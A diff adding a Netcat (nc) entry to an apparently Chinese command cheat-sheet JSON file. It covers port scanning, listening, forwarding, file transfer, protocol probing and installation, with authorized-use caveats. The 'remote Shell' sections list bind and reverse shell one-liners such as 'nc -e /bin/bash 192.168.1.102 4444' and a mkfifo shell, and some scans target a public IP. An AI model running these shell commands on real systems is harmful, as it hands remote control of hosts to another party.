@@ -1812,5 +1812,646 @@
       "tbf、sfq、netem 覆盖限速、公平调度与弱网模拟",
       "tc -s 统计配合 iperf3 / iftop 验证限速效果"
     ]
+  },
+  "nc-commands": {
+    "category": "netdiag",
+    "url": "https://www.cnblogs.com/zha0gongz1/p/12230026.html",
+    "card_summary": "Netcat（nc）网络调试：端口扫描、监听与连接、端口转发、文件传输、手工发包与 Shell 示例。",
+    "name": "nc",
+    "tagline": "端口扫描、监听连接、端口转发、文件传输与远程 Shell 等 {count} 条命令",
+    "icon": "plug",
+    "about": "nc（Netcat）被称为网络工具的“瑞士军刀”，可以在 TCP/UDP 上读写原始数据：既能作为客户端连接远端端口，也能作为服务端监听端口，常用于端口扫描、Banner 抓取、手工发送 HTTP/SMTP 等协议数据、临时文件传输、端口转发与远程 Shell 排查。\n\n本速查根据《NC使用教程》（cnblogs）整理，并补充了常见实现（netcat-openbsd / netcat-traditional / ncat）的参数差异与更稳妥的写法。传统版 netcat 支持 -e / -c / -L，部分 Linux 发行版默认的 OpenBSD 版不支持 -e，可用 netcat-traditional、ncat 或命名管道替代。请只在授权环境中测试端口与连接。",
+    "updated": "2026-12-19",
+    "groups": [
+      {
+        "name": "基础语法与常用参数",
+        "emoji": "📖",
+        "commands": [
+          {
+            "command": "nc [选项] [主机] [端口]",
+            "description": "通用语法：省略主机并配合 -l 进入监听模式"
+          },
+          {
+            "command": "nc -h",
+            "description": "查看帮助与全部参数（不同实现的输出略有差异）"
+          },
+          {
+            "command": "nc -l -p 4444",
+            "description": "监听本地 TCP 4444 端口（传统写法）"
+          },
+          {
+            "command": "nc -l 4444",
+            "description": "监听本地 TCP 4444 端口（OpenBSD / netcat-openbsd 写法）"
+          },
+          {
+            "command": "nc -L -p 4444",
+            "description": "监听模式，连接关闭后继续监听直到 Ctrl+C（传统版）"
+          },
+          {
+            "command": "nc -lk 4444",
+            "description": "监听并持续接受新连接（OpenBSD 的 -k 等价写法）"
+          },
+          {
+            "command": "nc -v 192.168.1.101 80",
+            "description": "连接目标端口并输出详细过程"
+          },
+          {
+            "command": "nc -vv 192.168.1.101 80",
+            "description": "输出更详细的连接、收发与错误信息"
+          },
+          {
+            "command": "nc -n 192.168.1.101 80",
+            "description": "跳过 DNS 解析，直接使用 IP 地址连接"
+          },
+          {
+            "command": "nc -i 2 192.168.1.101 80",
+            "description": "发送数据与扫描端口之间间隔 2 秒"
+          },
+          {
+            "command": "nc -o capture.hex 192.168.1.101 80",
+            "description": "把传输内容以十六进制记录到文件"
+          },
+          {
+            "command": "nc -r 192.168.1.101 80",
+            "description": "随机选择本地与远端端口"
+          },
+          {
+            "command": "nc -s 192.168.1.10 192.168.1.101 80",
+            "description": "绑定本地源 IP 为 192.168.1.10"
+          },
+          {
+            "command": "nc -t 192.168.1.101 23",
+            "description": "以 Telnet 交互方式连接"
+          },
+          {
+            "command": "nc -T 0x10 192.168.1.101 80",
+            "description": "设置 IP TOS 字段（0x10 表示最小延迟）"
+          },
+          {
+            "command": "nc -u 192.168.1.101 53",
+            "description": "使用 UDP 模式发送数据"
+          },
+          {
+            "command": "nc -w 3 -z 192.168.1.101 80",
+            "description": "连接超时设为 3 秒并做 Zero-I/O 扫描"
+          },
+          {
+            "command": "nc -d -l -p 4444",
+            "description": "无命令行界面，以后台模式监听（Windows 版）"
+          }
+        ]
+      },
+      {
+        "name": "端口扫描",
+        "emoji": "🔍",
+        "commands": [
+          {
+            "command": "nc -v 96.44.174.9 80",
+            "description": "扫描单个 IP 的指定端口，详细输出端口 Banner"
+          },
+          {
+            "command": "nc -v -z 96.44.174.9 80-1024",
+            "description": "扫描 TCP 端口段（文章示例，扫描速度较慢）"
+          },
+          {
+            "command": "nc -v -z -u 96.44.174.9 25-1024",
+            "description": "扫描 UDP 端口段（UDP 无连接，结果仅供参考）"
+          },
+          {
+            "command": "nc -nvv -w2 -z 96.44.174.9 80-1024",
+            "description": "不解析域名、超时 2 秒扫描端口段"
+          },
+          {
+            "command": "nc -zv 192.168.0.1 80 443 8080",
+            "description": "一次检查多个指定端口是否开放"
+          },
+          {
+            "command": "nc -zvw3 192.168.1.10 1-1024",
+            "description": "扫描 1-1024 常用端口，超时 3 秒"
+          },
+          {
+            "command": "nc -zv 192.168.1.10 22",
+            "description": "检查 SSH 22 端口是否开放"
+          },
+          {
+            "command": "nc -zvu 192.168.1.10 53",
+            "description": "检查 UDP 53 端口是否可达"
+          },
+          {
+            "command": "nc -zv 192.168.1.10 1-65535",
+            "description": "全端口扫描（耗时较长，建议配合 -w 使用）"
+          },
+          {
+            "command": "for p in 22 80 443 3306; do nc -zv 192.168.1.10 $p; done",
+            "description": "循环扫描常见端口（脚本化写法）"
+          },
+          {
+            "command": "nc -nv 192.168.1.10 22",
+            "description": "连接 SSH 端口抓取服务 Banner"
+          },
+          {
+            "command": "nc -nv 192.168.1.10 25",
+            "description": "连接 SMTP 端口查看欢迎信息"
+          }
+        ]
+      },
+      {
+        "name": "监听与连接",
+        "emoji": "🎧",
+        "commands": [
+          {
+            "command": "nc -l -p 520",
+            "description": "开启本机 TCP 520 端口并监听连接"
+          },
+          {
+            "command": "nc -l -v -p 520",
+            "description": "监听 520 端口并把连接信息输出到当前终端"
+          },
+          {
+            "command": "nc -nvv 192.168.1.101 520",
+            "description": "连接 192.168.1.101 的 520 端口"
+          },
+          {
+            "command": "nc -lvnp 4444",
+            "description": "常用组合：监听 TCP 4444 并显示详细日志（不解析域名）"
+          },
+          {
+            "command": "nc -lvup 5353",
+            "description": "监听 UDP 5353 端口"
+          },
+          {
+            "command": "nc -u 192.168.1.101 5353",
+            "description": "向目标 UDP 5353 端口发送数据"
+          },
+          {
+            "command": "nc -lvk 4444",
+            "description": "监听 4444 端口并保持监听，接受多个连接"
+          },
+          {
+            "command": "nc -l -p 80",
+            "description": "开启本机 TCP 80 端口并监听"
+          },
+          {
+            "command": "nc -nvv 192.168.0.1 80",
+            "description": "连接 192.168.0.1 的 80 端口"
+          },
+          {
+            "command": "nc -l -p 4444 -s 192.168.1.101",
+            "description": "只在指定本地 IP 上监听 4444 端口"
+          },
+          {
+            "command": "nc -l -p 4444 -q 1",
+            "description": "收到 EOF 后等待 1 秒退出（OpenBSD 版）"
+          },
+          {
+            "command": "nc -l -p 4444 -i 2",
+            "description": "监听并向连接间隔 2 秒发送数据"
+          }
+        ]
+      },
+      {
+        "name": "端口转发与代理",
+        "emoji": "🔀",
+        "commands": [
+          {
+            "command": "nc -l -p 8080 -c \"nc 192.168.1.101 80\"",
+            "description": "监听本地 8080 并把连接转发到目标 80（传统版 -c）"
+          },
+          {
+            "command": "rm -f /tmp/nc_fifo && mkfifo /tmp/nc_fifo",
+            "description": "创建命名管道，用于在监听与转发之间搭桥"
+          },
+          {
+            "command": "nc -l -p 8080 < /tmp/nc_fifo | nc 192.168.1.101 80 > /tmp/nc_fifo",
+            "description": "用命名管道把本地 8080 转发到 192.168.1.101:80"
+          },
+          {
+            "command": "nc -l -p 4444 -e /bin/sh",
+            "description": "把监听连接交给 /bin/sh（需支持 -e 的版本）"
+          },
+          {
+            "command": "nc -lvnp 4444 -c \"/bin/bash\"",
+            "description": "监听并执行 bash，类似 -e 的写法"
+          },
+          {
+            "command": "mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -l 4444 > /tmp/f",
+            "description": "无 -e 版本时用 FIFO 提供交互式 Shell"
+          },
+          {
+            "command": "nc -l -p 9000 | tar xzf -",
+            "description": "接收端直接解压通过 nc 传过来的 tar.gz 流"
+          },
+          {
+            "command": "tar czf - /path | nc 192.168.1.101 9000",
+            "description": "发送端把目录打包成 tar 流并发送"
+          },
+          {
+            "command": "nc -l -p 9000 > backup.tar.gz",
+            "description": "接收端把数据保存为压缩包"
+          },
+          {
+            "command": "nc 192.168.1.101 9000 < backup.tar.gz",
+            "description": "发送端把压缩包传给接收端"
+          }
+        ]
+      },
+      {
+        "name": "正向连接与远程 Shell",
+        "emoji": "🖥️",
+        "commands": [
+          {
+            "command": "nc -l -p 2012 -t -e C:\\Windows\\System32\\cmd.exe",
+            "description": "远程主机监听 2012 并绑定 cmd.exe（正向连接）"
+          },
+          {
+            "command": "nc -nvv 192.168.1.101 2012",
+            "description": "本地连接远程主机已绑定的 2012 端口"
+          },
+          {
+            "command": "nc -l -p 5354 -t -e C:\\Windows\\System32\\cmd.exe",
+            "description": "在 5354 端口绑定 cmd.exe（文章基本用法）"
+          },
+          {
+            "command": "nc -nvv 192.168.0.1 5354",
+            "description": "连接 192.168.0.1 上 5354 端口的远程 Shell"
+          },
+          {
+            "command": "nc -l -p 4444 -e /bin/bash",
+            "description": "Linux 正向连接：监听 4444 并绑定 bash"
+          },
+          {
+            "command": "nc 192.168.1.101 4444",
+            "description": "连接远程 Linux 主机上的 4444 端口"
+          },
+          {
+            "command": "nc -l -p 4444 -t -e /bin/sh",
+            "description": "监听并以 Telnet 交互方式绑定 sh"
+          },
+          {
+            "command": "nc -l -p 4444 -c \"cmd.exe\"",
+            "description": "监听并执行 cmd.exe（传统版 -c）"
+          },
+          {
+            "command": "nc -l -p 2012 -t -e cmd.exe",
+            "description": "简化的 Windows 正向连接绑定示例"
+          }
+        ]
+      },
+      {
+        "name": "反向连接与反弹 Shell",
+        "emoji": "🔁",
+        "commands": [
+          {
+            "command": "nc -l -vv -p 2012",
+            "description": "本地（拥有公网 IP 的主机）监听 2012 等待反向连接"
+          },
+          {
+            "command": "nc -t -e C:\\Windows\\System32\\cmd.exe 192.168.1.102 2012",
+            "description": "远程 Windows 主机反弹 cmd.exe 到 192.168.1.102:2012"
+          },
+          {
+            "command": "nc -t -e C:\\Windows\\System32\\cmd.exe 192.168.0.2 5354",
+            "description": "绑定 cmd.exe 并反向连接 192.168.0.2 的 5354（文章基本用法）"
+          },
+          {
+            "command": "nc -e cmd.exe 192.168.1.102 4444",
+            "description": "Windows 主机反弹 cmd.exe 到控制端 4444 端口"
+          },
+          {
+            "command": "nc -e /bin/sh 192.168.1.102 4444",
+            "description": "Linux/Unix 主机反弹 sh 到控制端"
+          },
+          {
+            "command": "nc -e /bin/bash 192.168.1.102 4444",
+            "description": "Linux 主机反弹 bash 到控制端"
+          },
+          {
+            "command": "nc -lvnp 4444 -s 0.0.0.0",
+            "description": "控制端监听所有地址的 4444 端口等待回连"
+          },
+          {
+            "command": "nc -l -p 4444 -v",
+            "description": "传统版监听写法（与反弹端端口保持一致）"
+          },
+          {
+            "command": "nc -t -e /bin/sh 192.168.1.102 4444",
+            "description": "以 Telnet 交互方式反弹 sh（传统版）"
+          },
+          {
+            "command": "./netcat 8.8.8.8 1234 -e /bin/sh",
+            "description": "源码编译的 netcat 反弹到 8.8.8.8:1234（文章示例）"
+          }
+        ]
+      },
+      {
+        "name": "文件传输与数据提交",
+        "emoji": "📦",
+        "commands": [
+          {
+            "command": "nc -vv 192.168.1.101 80 < C:\\http.txt",
+            "description": "把 http.txt 内容提交到目标 80 端口（文章示例）"
+          },
+          {
+            "command": "nc -v -n 192.168.1.101 80 < C:\\http.txt",
+            "description": "不解析域名提交自定义 HTTP 数据包"
+          },
+          {
+            "command": "nc -v -l -p 520 > D:\\sunzn.exe",
+            "description": "接收端监听 520 并把收到的数据保存为 sunzn.exe（文章示例）"
+          },
+          {
+            "command": "nc -v -n 192.168.1.101 520 < C:\\sunzn.exe",
+            "description": "发送端把 sunzn.exe 发送到接收端 520 端口"
+          },
+          {
+            "command": "nc -l -p 9000 > received.txt",
+            "description": "接收端把文本数据保存到 received.txt"
+          },
+          {
+            "command": "nc 192.168.1.101 9000 < send.txt",
+            "description": "发送端把 send.txt 发送到接收端"
+          },
+          {
+            "command": "nc -l -p 9000 > received.bin",
+            "description": "传输二进制文件：接收端保存为 received.bin"
+          },
+          {
+            "command": "nc 192.168.1.101 9000 < payload.bin",
+            "description": "传输二进制文件：发送端读取 payload.bin"
+          },
+          {
+            "command": "nc -q 1 -l -p 9000 < send.txt",
+            "description": "发送完毕后关闭连接（OpenBSD 版）"
+          },
+          {
+            "command": "nc -N 192.168.1.101 9000 < send.txt",
+            "description": "发送到 EOF 后关闭套接字（部分实现支持 -N）"
+          },
+          {
+            "command": "nc -vv 192.168.1.101 9000 < send.txt > reply.txt",
+            "description": "发送文件并保存对方返回内容"
+          }
+        ]
+      },
+      {
+        "name": "持续监听与蜜罐",
+        "emoji": "🍯",
+        "commands": [
+          {
+            "command": "nc -L -p 80",
+            "description": "开启并持续监听 80 端口，直到 Ctrl+C（传统版）"
+          },
+          {
+            "command": "nc -L -p 80 > C:\\log.txt",
+            "description": "持续监听 80 并把结果追加到日志（蜜罐场景）"
+          },
+          {
+            "command": "nc -L -p 80 < C:\\honeyport.txt",
+            "description": "持续监听 80，连接建立后发送 honeyport.txt 内容"
+          },
+          {
+            "command": "type C:\\honeyport.txt | nc -L -p 80",
+            "description": "把文件内容通过管道送入持续监听端口（文章蜜罐示例）"
+          },
+          {
+            "command": "nc -lk 8080 > access.log",
+            "description": "OpenBSD 持续监听并把收到的请求写入日志"
+          },
+          {
+            "command": "nc -l -p 520 > C:\\log.dat",
+            "description": "监听 520 端口并保存收到的数据到 log.dat"
+          },
+          {
+            "command": "nc -l -p 80 -v",
+            "description": "监听 80 并打印连接来源日志"
+          },
+          {
+            "command": "nc -L -p 80 -v",
+            "description": "传统版持续监听并打印详细连接信息"
+          },
+          {
+            "command": "nc -l -p 4444 -n",
+            "description": "监听 4444 且不解析来源地址做反向 DNS 查询"
+          }
+        ]
+      },
+      {
+        "name": "HTTP 请求与协议调试",
+        "emoji": "🌐",
+        "commands": [
+          {
+            "command": "printf 'GET / HTTP/1.0\\r\\nHost: example.com\\r\\n\\r\\n' | nc -v example.com 80",
+            "description": "手工发送 HTTP GET 请求并查看响应"
+          },
+          {
+            "command": "printf 'HEAD / HTTP/1.1\\r\\nHost: example.com\\r\\nConnection: close\\r\\n\\r\\n' | nc example.com 80",
+            "description": "只请求响应头并主动关闭连接"
+          },
+          {
+            "command": "printf 'GET / HTTP/1.1\\r\\nHost: example.com\\r\\n\\r\\n' | nc -w 5 example.com 80",
+            "description": "带 5 秒超时发送 HTTP/1.1 请求"
+          },
+          {
+            "command": "echo -e \"GET / HTTP/1.0\\r\\n\\r\\n\" | nc example.com 80",
+            "description": "简化版 HTTP 请求（Bash 的 echo -e）"
+          },
+          {
+            "command": "printf 'EHLO example.com\\r\\nQUIT\\r\\n' | nc -v 192.168.1.10 25",
+            "description": "测试 SMTP 服务并发送 EHLO / QUIT"
+          },
+          {
+            "command": "printf 'PING\\r\\n' | nc -v 192.168.1.10 6379",
+            "description": "测试 Redis 是否可访问（未鉴权时返回 PONG）"
+          },
+          {
+            "command": "nc -zv 192.168.1.10 80",
+            "description": "仅检测 HTTP 端口是否开放"
+          },
+          {
+            "command": "nc 192.168.1.10 80 < request.http",
+            "description": "把保存的 HTTP 请求文件发送到目标 80 端口"
+          },
+          {
+            "command": "nc -u -w 3 192.168.1.10 53 < dns-query.bin",
+            "description": "向 DNS 端口发送原始 UDP 查询报文"
+          }
+        ]
+      },
+      {
+        "name": "Linux 下安装与编译",
+        "emoji": "🐧",
+        "commands": [
+          {
+            "command": "wget http://sourceforge.net/projects/netcat/files/netcat/0.7.1/netcat-0.7.1.tar.gz/download -O netcat-0.7.1.tar.gz",
+            "description": "下载传统 netcat 0.7.1 源码包（文章示例）"
+          },
+          {
+            "command": "sudo apt install netcat-openbsd",
+            "description": "Debian/Ubuntu 安装 OpenBSD 版 netcat"
+          },
+          {
+            "command": "sudo apt install netcat-traditional",
+            "description": "Debian/Ubuntu 安装支持 -e 的传统版 netcat"
+          },
+          {
+            "command": "sudo yum install nc",
+            "description": "CentOS/RHEL 安装 nc"
+          },
+          {
+            "command": "tar zxvf netcat-0.7.1.tar.gz",
+            "description": "解压源码包"
+          },
+          {
+            "command": "cd netcat-0.7.1",
+            "description": "进入源码目录"
+          },
+          {
+            "command": "./configure",
+            "description": "检测编译环境并生成 Makefile"
+          },
+          {
+            "command": "make",
+            "description": "编译生成 netcat 可执行文件"
+          },
+          {
+            "command": "cd src",
+            "description": "进入生成 netcat 可执行文件的 src 目录"
+          },
+          {
+            "command": "./netcat -h",
+            "description": "查看自行编译的 netcat 帮助"
+          }
+        ]
+      },
+      {
+        "name": "重定向与后台执行",
+        "emoji": "🔗",
+        "commands": [
+          {
+            "command": "nc -l -p 4444 < input.txt",
+            "description": "用 < 把文件内容作为输入发送给连接"
+          },
+          {
+            "command": "nc -l -p 4444 > output.txt",
+            "description": "用 > 把收到的数据写入文件（覆盖）"
+          },
+          {
+            "command": "nc -l -p 4444 >> output.log",
+            "description": "用 >> 把收到的数据追加到日志文件"
+          },
+          {
+            "command": "nc -l -p 4444 > output.txt 2>&1",
+            "description": "同时把标准输出与错误输出保存到文件"
+          },
+          {
+            "command": "nc -l -p 4444 | tee output.txt",
+            "description": "一边在终端显示一边保存收到的数据"
+          },
+          {
+            "command": "nc -l -p 4444 > /dev/null &",
+            "description": "后台监听并丢弃收到的数据"
+          },
+          {
+            "command": "jobs",
+            "description": "查看后台运行的 nc 任务"
+          },
+          {
+            "command": "kill %1",
+            "description": "结束后台任务（如第 1 个后台 nc）"
+          },
+          {
+            "command": "timeout 10 nc -l -p 4444 > received.txt",
+            "description": "最多监听 10 秒后自动退出"
+          },
+          {
+            "command": "nc -v 192.168.1.10 80 < input.txt > response.txt",
+            "description": "发送文件同时把响应保存到 response.txt"
+          },
+          {
+            "command": "cat file.txt | nc 192.168.1.101 9000",
+            "description": "通过管道把 cat 输出发送到目标端口"
+          },
+          {
+            "command": "echo \"hello\" | nc -u 192.168.1.101 5353",
+            "description": "通过管道发送一行 UDP 数据"
+          },
+          {
+            "command": "@dir C:\\Windows >> D:\\log.txt",
+            "description": "Windows CMD 后台执行命令并追加输出（文章备注）"
+          },
+          {
+            "command": "dir C:\\Windows > D:\\log.txt",
+            "description": "Windows CMD 覆盖输出到文件（文章备注）"
+          },
+          {
+            "command": "dir C:\\Windows >> D:\\log.txt",
+            "description": "Windows CMD 追加输出到文件（文章备注）"
+          }
+        ]
+      }
+    ],
+    "recipes": [
+      {
+        "name": "批量检测端口连通性",
+        "command": "for p in 22 80 443; do nc -zvw2 192.168.1.10 $p; done"
+      },
+      {
+        "name": "探测 SSH 服务 Banner",
+        "command": "nc -nv 192.168.1.10 22"
+      },
+      {
+        "name": "手工发送 HTTP 请求",
+        "command": "printf 'GET / HTTP/1.0\\r\\nHost: example.com\\r\\n\\r\\n' | nc -w 5 example.com 80"
+      },
+      {
+        "name": "接收端保存上传压缩包",
+        "command": "nc -l -p 9000 > upload.tar.gz"
+      },
+      {
+        "name": "发送端打包并上传目录",
+        "command": "tar czf - ./data | nc 192.168.1.101 9000"
+      },
+      {
+        "name": "接收端流式解压目录",
+        "command": "nc -l -p 9000 | tar xzf -"
+      }
+    ],
+    "faqs": [
+      {
+        "question": "nc、ncat、socat 有什么区别？",
+        "answer": "nc 是经典 Netcat，体积小、参数简单；ncat 是 Nmap 项目维护的增强版，支持 SSL、访问控制与代理；socat 更偏向双向数据流转发，可连接文件、串口、TLS 等多种端点。不同 Linux 发行版自带的 nc 可能是 netcat-openbsd 或 netcat-traditional，参数并不完全一致。"
+      },
+      {
+        "question": "为什么执行 nc -e 报 invalid option？",
+        "answer": "Debian/Ubuntu 默认的 netcat-openbsd 移除了 -e / -c 选项。可安装 netcat-traditional 或 ncat，或改用命名管道（mkfifo）配合 /bin/sh 实现同样效果。执行前先用 nc -h 确认当前版本支持的参数。"
+      },
+      {
+        "question": "监听后客户端为什么连不上？",
+        "answer": "先确认监听地址与端口：ss -lntp 或 netstat -lntp 查看 nc 是否真的在监听；云主机还要检查安全组与防火墙（ufw/firewalld/iptables）；监听 0.0.0.0 或 -s 指定网卡地址，并确认客户端访问的是同一网段可达的 IP。"
+      },
+      {
+        "question": "扫描 UDP 端口为什么经常没有结果？",
+        "answer": "UDP 是无连接协议，-z -u 只是发送探测包并等待响应，目标不回应、被防火墙丢弃或应用不按套路回复时都可能显示 open|filtered 或超时。需要更准确的 UDP 扫描可结合 nmap -sU 或针对具体协议发送有效请求。"
+      },
+      {
+        "question": "传输文件时卡住或文件不完整怎么办？",
+        "answer": "确认接收端先监听、发送端再连接，方向不要写反；传输二进制文件不要经过会转换换行的文本管道；发送完成后用 -q 1（OpenBSD）或 -N 关闭连接，并在两端用 sha256sum 校验文件一致性。"
+      },
+      {
+        "question": "-p 在监听和连接时含义一样吗？",
+        "answer": "不一样。监听时 -p 指定本地监听端口（传统写法 nc -l -p 4444，OpenBSD 可简写 nc -l 4444）；连接远端时端口通常直接跟在主机后面，传统 netcat 的 -p 表示本地源端口，部分实现行为不同，建议先用 nc -h 核对。"
+      },
+      {
+        "question": "反弹 Shell 和端口转发有哪些风险？",
+        "answer": "这些命令会暴露交互式 Shell 或转发通道，仅应在授权的测试环境与资产上使用；生产环境应通过防火墙、安全组、SSH 隧道或受控跳板机限制来源，并在使用后及时关闭监听端口。"
+      }
+    ],
+    "highlights": [
+      "支持 TCP/UDP 连接、监听、端口扫描、文件传输与手工发包",
+      "覆盖经典 netcat 参数：-l / -p / -v / -z / -w / -u / -e / -L 等",
+      "与管道、重定向、FIFO 组合可实现端口转发、代理与远程 Shell",
+      "区分 netcat-openbsd / netcat-traditional / ncat 的实现差异",
+      "轻量无依赖，适合排查网络连通性与临时传输文件"
+    ]
   }
 }
